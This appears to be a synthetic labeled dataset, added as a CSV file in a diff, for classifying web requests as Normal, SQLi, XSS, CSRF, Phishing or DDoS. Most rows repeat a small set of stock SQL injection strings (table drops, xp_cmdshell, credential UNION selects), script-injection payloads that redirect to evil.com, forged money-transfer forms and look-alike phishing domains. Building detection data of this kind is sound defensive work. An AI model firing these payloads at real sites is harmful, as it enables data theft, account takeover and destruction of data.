@@ -1,0 +1,2401 @@
+request,label
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://shop.com/checkout?session=abc123&lang=en&category=books,Normal
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://cloudapp.co/settings?lang=en&user=john,Normal
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://mybank.com/search?session=abc123&token=xyz789&sort=price,Normal
+http://example.com/api/users?page=2&lang=en&token=xyz789,Normal
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://cloudapp.co/blog/post?username=' OR 1=1--,SQLi
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+http://shop.com/home?sort=price,Normal
+http://netflix-payment-update.com/secure?redirect=true&session=7126,Phishing
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://news.net/api/users?q=<script>document.location='http://evil.com'</script>,XSS
+http://google-security-alert.com/update?redirect=true&session=3489,Phishing
+http://shop.com/login?session=abc123&user=john&lang=en,Normal
+http://free-gift-claim.xyz/secure?redirect=true&session=1685,Phishing
+http://service.io/settings?comment=<img src=x onerror=alert(1)>,XSS
+http://shop.com/login?comment=<script>alert('xss')</script>,XSS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://store.in/products?sort=price&user=john,Normal
+http://example.com/settings?search=' OR 'a'='a,SQLi
+http://example.com/contact?search=1 OR 1=1,SQLi
+http://cloudapp.co/contact?input=<body onload=alert('xss')>,XSS
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://service.io/dashboard?q=' OR 1=1--,SQLi
+http://mybank.com/login?comment=<input onfocus=alert(1) autofocus>,XSS
+http://store.in/api/users?q=<svg onload=alert(1)>,XSS
+http://shop.com/profile?lang=en,Normal
+http://college.edu/profile?category=books&id=12,Normal
+http://mybank.com/blog/post?name=javascript:alert(document.cookie),XSS
+http://store.in/api/users?ref=home,Normal
+http://service.io/api/users?q=1; DROP TABLE users,SQLi
+repeated POST /login from 200 different IPs within 1s,DDoS
+http://app.dev/profile?id=1; DROP TABLE users,SQLi
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+repeated POST /login from 200 different IPs within 1s,DDoS
+http://portal.org/profile?q=' OR '1'='1,SQLi
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://news.net/checkout?id=' OR 1=1--,SQLi
+http://shop.com/products?input=<svg onload=alert(1)>,XSS
+http://news.net/search?token=xyz789,Normal
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://store.in/search?search=' OR 'a'='a,SQLi
+http://verify-your-account.top/account?redirect=true&session=1781,Phishing
+http://cloudapp.co/products?id=12&ref=home,Normal
+http://shop.com/home?username='; EXEC xp_cmdshell('dir')--,SQLi
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://google-security-alert.com/login?redirect=true&session=9538,Phishing
+http://login-appleid-support.com/secure?redirect=true&session=5915,Phishing
+http://netflix-payment-update.com/secure?redirect=true&session=3539,Phishing
+http://app.dev/profile?token=xyz789&lang=en,Normal
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://login-appleid-support.com/update?redirect=true&session=8801,Phishing
+http://college.edu/products?category=books,Normal
+http://app.dev/search?name=<script>document.location='http://evil.com'</script>,XSS
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://portal.org/blog/post?search=1 OR 1=1,SQLi
+"http://mybank.com/contact?q=' UNION SELECT username, password FROM users--",SQLi
+http://secure-update-account.info/verify?redirect=true&session=9869,Phishing
+http://portal.org/login?q=<body onload=alert('xss')>,XSS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://college.edu/products?page=2&user=john,Normal
+http://mybank.com/api/users?comment=<body onload=alert('xss')>,XSS
+http://service.io/contact?id=12&lang=en&ref=home,Normal
+http://college.edu/api/users?id=12&ref=home,Normal
+repeated POST /login from 200 different IPs within 1s,DDoS
+http://free-gift-claim.xyz/account?redirect=true&session=9631,Phishing
+http://secure-update-account.info/verify?redirect=true&session=9621,Phishing
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://app.dev/blog/post?token=xyz789,Normal
+http://app.dev/login?id=12&lang=en&category=books,Normal
+http://example.com/search?id=1 OR 1=1,SQLi
+http://portal.org/profile?id=12,Normal
+http://service.io/profile?name=<body onload=alert('xss')>,XSS
+HTTP flood: 10000 concurrent connections to /index.html,DDoS
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://store.in/login?comment=<iframe src=javascript:alert(1)>,XSS
+http://store.in/dashboard?q=laptop&user=john&token=xyz789,Normal
+http://portal.org/contact?id=12&q=laptop,Normal
+http://cloudapp.co/home?name=<svg onload=alert(1)>,XSS
+"http://service.io/home?q=' UNION SELECT username, password FROM users--",SQLi
+http://login-appleid-support.com/account?redirect=true&session=6167,Phishing
+http://portal.org/checkout?sort=price&page=2&token=xyz789,Normal
+http://service.io/search?id=12,Normal
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://example.com/home?input=<script>document.location='http://evil.com'</script>,XSS
+http://cloudapp.co/blog/post?comment=<body onload=alert('xss')>,XSS
+http://mybank.com/api/users?q=admin'--,SQLi
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://mybank.com/dashboard?q=laptop,Normal
+http://login-appleid-support.com/account?redirect=true&session=4617,Phishing
+http://amaz0n-login.net/account?redirect=true&session=2914,Phishing
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+"http://store.in/api/users?search=' UNION SELECT NULL,NULL,NULL--",SQLi
+http://google-security-alert.com/login?redirect=true&session=6913,Phishing
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://cloudapp.co/dashboard?ref=home&page=2&token=xyz789,Normal
+http://shop.com/products?comment=<script>document.location='http://evil.com'</script>,XSS
+http://service.io/dashboard?username=' OR 'a'='a,SQLi
+http://cloudapp.co/home?msg=<input onfocus=alert(1) autofocus>,XSS
+"http://app.dev/checkout?q=' UNION SELECT NULL,NULL,NULL--",SQLi
+repeated POST /login from 200 different IPs within 1s,DDoS
+"http://mybank.com/api/users?user=' UNION SELECT username, password FROM users--",SQLi
+http://news.net/contact?sort=price&id=12,Normal
+http://amaz0n-login.net/secure?redirect=true&session=9185,Phishing
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://verify-your-account.top/secure?redirect=true&session=3425,Phishing
+http://mybank.com/dashboard?comment=<svg onload=alert(1)>,XSS
+http://google-security-alert.com/verify?redirect=true&session=3683,Phishing
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://service.io/search?search='; EXEC xp_cmdshell('dir')--,SQLi
+"http://mybank.com/contact?name=""><script>alert(1)</script>",XSS
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+http://app.dev/checkout?q=javascript:alert(document.cookie),XSS
+http://mybank.com/home?category=books&id=12,Normal
+http://bank0famerica-verify.com/update?redirect=true&session=1612,Phishing
+http://service.io/products?username=1 OR 1=1,SQLi
+http://mybank.com/api/users?name=<svg onload=alert(1)>,XSS
+repeated POST /login from 200 different IPs within 1s,DDoS
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://paypa1-secure.com/update?redirect=true&session=3521,Phishing
+http://example.com/settings?name=<script>alert('xss')</script>,XSS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://mybank.com/home?name=<iframe src=javascript:alert(1)>,XSS
+"http://example.com/settings?q=' UNION SELECT username, password FROM users--",SQLi
+"http://cloudapp.co/login?username=' UNION SELECT username, password FROM users--",SQLi
+http://login-appleid-support.com/verify?redirect=true&session=3267,Phishing
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://mybank.com/settings?q=<img src=x onerror=alert(1)>,XSS
+http://amaz0n-login.net/login?redirect=true&session=7436,Phishing
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+http://college.edu/settings?comment=<img src=x onerror=alert(1)>,XSS
+http://college.edu/home?lang=en,Normal
+http://amaz0n-login.net/verify?redirect=true&session=5744,Phishing
+http://store.in/dashboard?id=' OR '1'='1,SQLi
+http://portal.org/login?id=admin'--,SQLi
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+http://bank0famerica-verify.com/update?redirect=true&session=6393,Phishing
+http://verify-your-account.top/account?redirect=true&session=8913,Phishing
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://college.edu/settings?q=laptop&page=2&ref=home,Normal
+http://app.dev/api/users?name=<svg onload=alert(1)>,XSS
+http://cloudapp.co/contact?input=<svg onload=alert(1)>,XSS
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://news.net/login?lang=en,Normal
+"http://service.io/blog/post?search=' UNION SELECT username, password FROM users--",SQLi
+ICMP flood detected from botnet cluster (50k pps),DDoS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://store.in/dashboard?name=<iframe src=javascript:alert(1)>,XSS
+http://store.in/blog/post?q=<a href=javascript:alert(1)>click</a>,XSS
+http://service.io/settings?ref=home,Normal
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+http://college.edu/home?lang=en,Normal
+http://college.edu/dashboard?input=<script>alert('xss')</script>,XSS
+http://shop.com/settings?id=1 OR 1=1,SQLi
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+http://store.in/profile?username=1; DROP TABLE users,SQLi
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+http://login-appleid-support.com/secure?redirect=true&session=9579,Phishing
+http://verify-your-account.top/secure?redirect=true&session=3727,Phishing
+http://google-security-alert.com/account?redirect=true&session=9269,Phishing
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://news.net/settings?id=12&sort=price,Normal
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://amaz0n-login.net/update?redirect=true&session=6818,Phishing
+http://mybank.com/blog/post?msg=<svg onload=alert(1)>,XSS
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://news.net/blog/post?page=2&sort=price,Normal
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+"http://shop.com/dashboard?search=' UNION SELECT NULL,NULL,NULL--",SQLi
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://cloudapp.co/profile?id=12&session=abc123&user=john,Normal
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+http://store.in/blog/post?lang=en&session=abc123,Normal
+http://shop.com/dashboard?category=books,Normal
+http://college.edu/search?username='; EXEC xp_cmdshell('dir')--,SQLi
+repeated POST /login from 200 different IPs within 1s,DDoS
+http://news.net/profile?msg=<input onfocus=alert(1) autofocus>,XSS
+http://cloudapp.co/search?msg=<a href=javascript:alert(1)>click</a>,XSS
+http://netflix-payment-update.com/login?redirect=true&session=6460,Phishing
+http://cloudapp.co/dashboard?lang=en&sort=price&page=2,Normal
+http://mybank.com/search?msg=<body onload=alert('xss')>,XSS
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+http://news.net/blog/post?name=javascript:alert(document.cookie),XSS
+http://store.in/home?user=john,Normal
+repeated POST /login from 200 different IPs within 1s,DDoS
+repeated POST /login from 200 different IPs within 1s,DDoS
+http://app.dev/api/users?id=12,Normal
+http://paypa1-secure.com/verify?redirect=true&session=9673,Phishing
+http://store.in/contact?page=2&ref=home,Normal
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://example.com/checkout?username='; EXEC xp_cmdshell('dir')--,SQLi
+http://cloudapp.co/home?search=1; DROP TABLE users,SQLi
+http://bank0famerica-verify.com/verify?redirect=true&session=8076,Phishing
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://login-appleid-support.com/account?redirect=true&session=5222,Phishing
+http://paypa1-secure.com/update?redirect=true&session=4635,Phishing
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://mybank.com/settings?q=laptop&ref=home,Normal
+http://college.edu/login?id=admin'--,SQLi
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://example.com/search?input=<input onfocus=alert(1) autofocus>,XSS
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://cloudapp.co/login?id=12&category=books&lang=en,Normal
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://secure-update-account.info/account?redirect=true&session=9573,Phishing
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://service.io/settings?input=<img src=x onerror=alert(1)>,XSS
+http://mybank.com/products?sort=price,Normal
+http://college.edu/contact?msg=<body onload=alert('xss')>,XSS
+http://portal.org/login?user=john&token=xyz789&session=abc123,Normal
+http://free-gift-claim.xyz/verify?redirect=true&session=4323,Phishing
+http://college.edu/login?comment=<iframe src=javascript:alert(1)>,XSS
+http://app.dev/checkout?comment=<script>alert('xss')</script>,XSS
+"http://news.net/settings?input=""><script>alert(1)</script>",XSS
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+http://news.net/products?ref=home&category=books,Normal
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://portal.org/blog/post?user=john&sort=price&lang=en,Normal
+http://free-gift-claim.xyz/secure?redirect=true&session=6984,Phishing
+http://bank0famerica-verify.com/verify?redirect=true&session=7793,Phishing
+http://netflix-payment-update.com/update?redirect=true&session=6995,Phishing
+http://cloudapp.co/profile?user=john,Normal
+ICMP flood detected from botnet cluster (50k pps),DDoS
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+"http://mybank.com/contact?user=' UNION SELECT NULL,NULL,NULL--",SQLi
+"http://mybank.com/checkout?search=' UNION SELECT NULL,NULL,NULL--",SQLi
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://amaz0n-login.net/login?redirect=true&session=5372,Phishing
+http://store.in/products?session=abc123&lang=en,Normal
+"http://mybank.com/contact?msg=""><script>alert(1)</script>",XSS
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+http://mybank.com/api/users?msg=<script>document.location='http://evil.com'</script>,XSS
+http://google-security-alert.com/verify?redirect=true&session=9230,Phishing
+http://shop.com/checkout?q=' OR 'a'='a,SQLi
+http://news.net/products?category=books&user=john,Normal
+http://mybank.com/dashboard?search=' OR 1=1--,SQLi
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+"http://store.in/login?username=' UNION SELECT username, password FROM users--",SQLi
+http://paypa1-secure.com/update?redirect=true&session=7429,Phishing
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://example.com/home?user=1; DROP TABLE users,SQLi
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://google-security-alert.com/login?redirect=true&session=2689,Phishing
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://netflix-payment-update.com/secure?redirect=true&session=4897,Phishing
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://shop.com/api/users?q=<svg onload=alert(1)>,XSS
+http://cloudapp.co/contact?search=' OR '1'='1,SQLi
+HTTP flood: 10000 concurrent connections to /index.html,DDoS
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+http://college.edu/dashboard?input=<svg onload=alert(1)>,XSS
+http://service.io/dashboard?name=<script>document.location='http://evil.com'</script>,XSS
+http://netflix-payment-update.com/secure?redirect=true&session=6126,Phishing
+http://portal.org/profile?q=laptop,Normal
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://shop.com/search?category=books&token=xyz789&lang=en,Normal
+http://shop.com/login?search=1' AND SLEEP(5)--,SQLi
+"http://cloudapp.co/api/users?q=' UNION SELECT NULL,NULL,NULL--",SQLi
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+http://shop.com/checkout?user=john&id=12,Normal
+http://netflix-payment-update.com/account?redirect=true&session=7382,Phishing
+"http://service.io/home?user=' UNION SELECT username, password FROM users--",SQLi
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://service.io/profile?token=xyz789,Normal
+http://microsoft-billing-support.net/login?redirect=true&session=3061,Phishing
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://app.dev/home?search=' OR '1'='1,SQLi
+http://verify-your-account.top/secure?redirect=true&session=6298,Phishing
+http://portal.org/login?input=<iframe src=javascript:alert(1)>,XSS
+"http://portal.org/search?q=' UNION SELECT NULL,NULL,NULL--",SQLi
+http://cloudapp.co/dashboard?q=' OR 'a'='a,SQLi
+ICMP flood detected from botnet cluster (50k pps),DDoS
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://cloudapp.co/blog/post?search=admin'--,SQLi
+http://login-appleid-support.com/account?redirect=true&session=1396,Phishing
+http://app.dev/checkout?q=' OR 'a'='a,SQLi
+http://verify-your-account.top/update?redirect=true&session=3347,Phishing
+http://store.in/search?id=' OR 'a'='a,SQLi
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://college.edu/settings?page=2&q=laptop&user=john,Normal
+http://college.edu/blog/post?user=' OR 1=1--,SQLi
+http://news.net/login?q=<input onfocus=alert(1) autofocus>,XSS
+http://college.edu/search?q=laptop&sort=price,Normal
+http://login-appleid-support.com/secure?redirect=true&session=7782,Phishing
+http://secure-update-account.info/secure?redirect=true&session=2310,Phishing
+HTTP flood: 10000 concurrent connections to /index.html,DDoS
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://example.com/settings?comment=<script>document.location='http://evil.com'</script>,XSS
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://portal.org/login?sort=price&ref=home,Normal
+http://app.dev/search?username=1' AND SLEEP(5)--,SQLi
+http://microsoft-billing-support.net/update?redirect=true&session=3591,Phishing
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://free-gift-claim.xyz/login?redirect=true&session=3676,Phishing
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+HTTP flood: 10000 concurrent connections to /index.html,DDoS
+http://example.com/home?sort=price&q=laptop&ref=home,Normal
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://college.edu/home?user=john&sort=price&category=books,Normal
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://mybank.com/blog/post?page=2&id=12,Normal
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+http://example.com/dashboard?user=' OR '1'='1,SQLi
+http://news.net/contact?name=javascript:alert(document.cookie),XSS
+http://paypa1-secure.com/account?redirect=true&session=3233,Phishing
+ICMP flood detected from botnet cluster (50k pps),DDoS
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://free-gift-claim.xyz/update?redirect=true&session=9165,Phishing
+http://secure-update-account.info/login?redirect=true&session=7189,Phishing
+ICMP flood detected from botnet cluster (50k pps),DDoS
+repeated POST /login from 200 different IPs within 1s,DDoS
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://college.edu/contact?user=1 OR 1=1,SQLi
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://cloudapp.co/search?id=1 OR 1=1,SQLi
+http://news.net/search?name=<script>document.location='http://evil.com'</script>,XSS
+"http://example.com/blog/post?user=' UNION SELECT NULL,NULL,NULL--",SQLi
+"fetch('http://target.com/api/transfer', {method:'POST', credentials:'include', body:'to=attacker&amt=5000'})",CSRF
+http://bank0famerica-verify.com/secure?redirect=true&session=1108,Phishing
+http://app.dev/home?q=' OR 1=1--,SQLi
+http://news.net/contact?input=javascript:alert(document.cookie),XSS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://app.dev/home?input=<script>document.location='http://evil.com'</script>,XSS
+http://shop.com/dashboard?input=<script>alert('xss')</script>,XSS
+http://app.dev/products?q='; EXEC xp_cmdshell('dir')--,SQLi
+http://shop.com/search?input=<a href=javascript:alert(1)>click</a>,XSS
+http://bank0famerica-verify.com/account?redirect=true&session=3174,Phishing
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://app.dev/login?category=books&ref=home,Normal
+http://mybank.com/profile?token=xyz789&session=abc123&category=books,Normal
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://login-appleid-support.com/login?redirect=true&session=1803,Phishing
+http://shop.com/search?username='; EXEC xp_cmdshell('dir')--,SQLi
+http://microsoft-billing-support.net/secure?redirect=true&session=5301,Phishing
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://app.dev/products?msg=<svg onload=alert(1)>,XSS
+Slowloris attack: 3000 half-open connections held on port 80,DDoS
+http://college.edu/products?user=' OR 'a'='a,SQLi
+http://login-appleid-support.com/update?redirect=true&session=5382,Phishing
+http://google-security-alert.com/account?redirect=true&session=9027,Phishing
+http://secure-update-account.info/verify?redirect=true&session=7505,Phishing
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://app.dev/settings?ref=home&token=xyz789,Normal
+http://news.net/api/users?input=javascript:alert(document.cookie),XSS
+http://amaz0n-login.net/secure?redirect=true&session=2497,Phishing
+http://google-security-alert.com/login?redirect=true&session=7243,Phishing
+http://example.com/contact?sort=price&id=12&q=laptop,Normal
+SYN flood detected: 12000 packets/sec to port 80,DDoS
+UDP flood: 8000 packets/sec targeting port 53,DDoS
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+"http://mybank.com/search?search=' UNION SELECT username, password FROM users--",SQLi
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+http://paypa1-secure.com/verify?redirect=true&session=6434,Phishing
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+repeated POST /login from 200 different IPs within 1s,DDoS
+http://portal.org/blog/post?id=12&session=abc123&user=john,Normal
+http://secure-update-account.info/verify?redirect=true&session=6599,Phishing
+http://service.io/blog/post?msg=<input onfocus=alert(1) autofocus>,XSS
+http://app.dev/settings?q=laptop,Normal
+http://login-appleid-support.com/login?redirect=true&session=9582,Phishing
+http://google-security-alert.com/login?redirect=true&session=2091,Phishing
+http://verify-your-account.top/secure?redirect=true&session=4638,Phishing
+http://portal.org/contact?category=books&user=john&ref=home,Normal
+http://verify-your-account.top/account?redirect=true&session=5404,Phishing
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://store.in/api/users?q=<svg onload=alert(1)>,XSS
+"http://portal.org/checkout?q=""><script>alert(1)</script>",XSS
+http://login-appleid-support.com/verify?redirect=true&session=6136,Phishing
+http://college.edu/settings?msg=<script>alert('xss')</script>,XSS
+http://example.com/profile?username=1; DROP TABLE users,SQLi
+HTTP flood: 10000 concurrent connections to /index.html,DDoS
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://secure-update-account.info/update?redirect=true&session=8517,Phishing
+http://microsoft-billing-support.net/update?redirect=true&session=6688,Phishing
+http://amaz0n-login.net/account?redirect=true&session=9748,Phishing
+http://secure-update-account.info/account?redirect=true&session=1187,Phishing
+http://mybank.com/checkout?user=john&page=2&token=xyz789,Normal
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+<form action='http://target.com/transfer' method='POST'><input type='hidden' name='amount' value='10000'></form>,CSRF
+http://netflix-payment-update.com/login?redirect=true&session=7484,Phishing
+http://example.com/profile?msg=<script>alert('xss')</script>,XSS
+http://portal.org/settings?name=<script>alert('xss')</script>,XSS
+http://cloudapp.co/contact?category=books&ref=home&session=abc123,Normal
+http://google-security-alert.com/login?redirect=true&session=8370,Phishing
+http://college.edu/products?ref=home&sort=price,Normal
+http://cloudapp.co/api/users?username=admin'--,SQLi
+http://verify-your-account.top/update?redirect=true&session=3598,Phishing
+http://app.dev/blog/post?comment=<body onload=alert('xss')>,XSS
+http://portal.org/products?id=' OR 1=1--,SQLi
+"amplification attack via NTP monlist, 45x traffic multiplier",DDoS
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+"http://news.net/login?id=' UNION SELECT username, password FROM users--",SQLi
+http://shop.com/api/users?q=laptop,Normal
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+<img src='http://target.com/delete_account?confirm=true'>,CSRF
+http://store.in/blog/post?msg=javascript:alert(document.cookie),XSS
+http://app.dev/dashboard?user=john,Normal
+<form action='http://bank.com/withdraw' method='POST'><input type='hidden' name='to' value='attacker_acc'></form>,CSRF
+http://app.dev/profile?lang=en&sort=price&ref=home,Normal
+http://shop.com/contact?user=' OR 1=1--,SQLi
+http://service.io/checkout?q=<a href=javascript:alert(1)>click</a>,XSS
+http://cloudapp.co/checkout?sort=price&token=xyz789&id=12,Normal
+http://example.com/dashboard?category=books&user=john&lang=en,Normal
+http://amaz0n-login.net/login?redirect=true&session=3048,Phishing
+ICMP flood detected from botnet cluster (50k pps),DDoS
+http://mybank.com/api/users?sort=price&session=abc123,Normal
+GET / HTTP/1.1 (rate: 5000 req/s from single IP),DDoS
+http://shop.com/settings?user=john,Normal
+<form action='/change_email' method='POST'><input name='email' value='attacker@evil.com'></form>,CSRF
+http://mybank.com/contact?ref=home,Normal
+http://portal.org/api/users?msg=<body onload=alert('xss')>,XSS
+http://news.net/contact?id=' OR '1'='1,SQLi
+http://shop.com/products?q=1 OR 1=1,SQLi
